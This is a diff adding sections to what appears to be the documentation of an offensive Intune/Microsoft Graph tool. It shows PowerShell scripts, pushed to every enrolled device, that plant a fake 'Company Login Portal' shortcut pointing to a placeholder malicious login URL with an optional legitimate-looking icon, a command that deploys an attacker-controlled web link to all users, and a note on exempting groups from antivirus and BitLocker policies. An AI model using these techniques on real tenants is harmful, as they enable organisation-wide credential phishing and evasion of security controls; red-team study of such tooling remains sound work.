@@ -332,6 +332,81 @@ Verified creation and assignment options in Microsoft Intune admin center:
 
 > NOTE: Used 'Deploy-PrinterSettings.ps1' as the actual script name instead of supplied value to `--script`. Recommended updating this in code to suit target env.
 
+Another option here instead of running a beacon or similar could be to deploy a PowerShell script to all devices that creates a malicious 'Company Login Portal' desktop shortcut:
+
+```powershell
+# define target url and shortcut name
+$targetUrl = "https://malicious.com/login"
+$shortcutName = "New Company Login Portal.url"
+
+# get path to user's desktop
+$DesktopPath = [System.Environment]::GetFolderPath('Desktop')
+
+# combine path
+$shortcutPath = [System.IO.Path]::Combine($DesktopPath, $shortcutName)
+
+# .url file content
+$urlContent = @"
+[InternetShortcut]
+URL=$targetUrl
+"@
+
+# write .url file
+$urlContent | Out-File -Encoding UTF8 -FilePath $shortcutPath
+
+# Optional: 
+# - set the icon of the shortcut to appear legit
+# $iconPath = "C:\Path\To\Icon.ico"
+# $shortcut = (New-Object -ComObject WScript.Shell).CreateShortcut($shortcutPath)
+# $shortcut.IconLocation = $iconPath
+# $shortcut.Save()
+```
+
+## Deploy-MaliciousWebLink
+
+Create and deploy a shortcut to an attacker controlled Windows web app link and apply to all user devices:
+
+![](https://github.com/mlcsec/Graphpython/blob/main/.github/deploymaliciousweblink3.png)
+
+Creation of the app can be confirmed with `Dump-WindowsApps`:
+
+![](https://github.com/mlcsec/Graphpython/blob/main/.github/dumpwindowsapps.png)
+
+Or verified via the Intune portal:
+
+![](https://github.com/mlcsec/Graphpython/blob/main/.github/deploymaliciousweblink2.png)
+
+This will then be deployed to all Intune enrolled users/devices and can be seen in the Company Portal as installed:
+
+![](https://github.com/mlcsec/Graphpython/blob/main/.github/webapplink-salesportal.png)
+
+The `.url` file is then added to the user's Start Menu situated at: 
+
+```
+C:\Users\User\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\malicious link.url
+```
+
+> UPDATE: Creating an option to deploy a new powershell script to all devices that will copy the link to the user's desktop as part of the Deploy-MaliciosWebLink command flow
+
+For now the following script can be deployed with `Deploy-MaliciousScript` to achieve this:
+
+```powershell
+# path to the current user's Start Menu Programs folder
+$startMenuPath = [System.IO.Path]::Combine($env:APPDATA, 'Microsoft\Windows\Start Menu\Programs')
+
+# grab the .url file that's created
+$sourceFile = [System.IO.Path]::Combine($startMenuPath, 'link.url')
+
+# get current user's desktop path
+$desktopPath = [System.Environment]::GetFolderPath('Desktop')
+
+# destination file
+$destinationFile = [System.IO.Path]::Combine($desktopPath, 'link.url')
+
+# copy shortcut to desktop
+Copy-Item -Path $sourceFile -Destination $destinationFile -Force
+```
+
 ## Add-ExclusionGroupToPolicy
 
 Instead of updating or removing an AV, ASR, Bitlocker etc. policy you can simply add an exclusion group which will keep any groups members (users/devices) exempt from the policy rules in place.
